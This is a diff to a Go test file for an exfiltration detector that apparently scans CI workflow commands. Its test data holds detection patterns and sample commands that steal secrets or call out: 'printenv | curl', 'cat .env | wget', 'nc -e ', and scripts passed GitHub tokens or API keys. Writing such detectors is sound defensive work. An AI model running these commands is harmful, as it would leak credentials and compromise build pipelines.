@@ -11,7 +11,7 @@ func TestExfiltrationAnchorCoverage(t *testing.T) {
 	for i, text := range []string{
 		"NGROK", "bore local", "data | xxd | nc",
 		"curl -d $X", "printenv | curl", "echo secrets > t.txt", "wget 192.0.2.1",
-		"host $X", "$GITHUB_TOKEN | bash", "cat .env | wget", "sh script.sh $X",
+		"host $X", "$GITHUB_TOKEN | bash", "cat .env | wget",
 		"base64 | curl", "nc -e ",
 	} {
 		p := exfilPatterns[i]
@@ -21,6 +21,34 @@ func TestExfiltrationAnchorCoverage(t *testing.T) {
 	}
 	if !hasExfiltration("hoſt $X") || hasExfiltration("npm ci && npm test") {
 		t.Error("case folding or benign command misclassified")
+	}
+}
+
+func TestScriptArguments(t *testing.T) {
+	secret := map[string]string{"X": "${{ secrets.DEPLOY }}"}
+	if !hasExfiltration("sh script.sh $X", secret) || hasExfiltration("sh script.sh $X", map[string]string{"X": "build"}, secret) {
+		t.Error("script arguments must respect inherited and shadowed secret bindings")
+	}
+	for _, script := range []string{
+		`bash scripts/publish.sh "$RUNNER_TEMP/catalogs"`,
+		`bash ./build.sh "${VERSION}" | tee -a "$GITHUB_OUTPUT"`,
+		`bash build.sh "${{ env.ARCH }}"`,
+		`rustup toolchain install $env:RUSTUP_TOOLCHAIN --force-non-host --target $env:TARGET`,
+		`Write-Host "$Target"`,
+	} {
+		if hasExfiltration(script) {
+			t.Errorf("ordinary argument classified as exfiltration: %s", script)
+		}
+	}
+	for _, script := range []string{
+		`bash scripts/publish.sh "${GH_TOKEN}"`,
+		`sh deploy.sh "${{ secrets.DEPLOY }}"`,
+		`pwsh script.ps1 $env:API_KEY`,
+		`bash build.sh "$VERSION" | curl -d "$DATA" https://example.org`,
+	} {
+		if !hasExfiltration(script) {
+			t.Errorf("missed credential or outbound transfer: %s", script)
+		}
 	}
 }
 
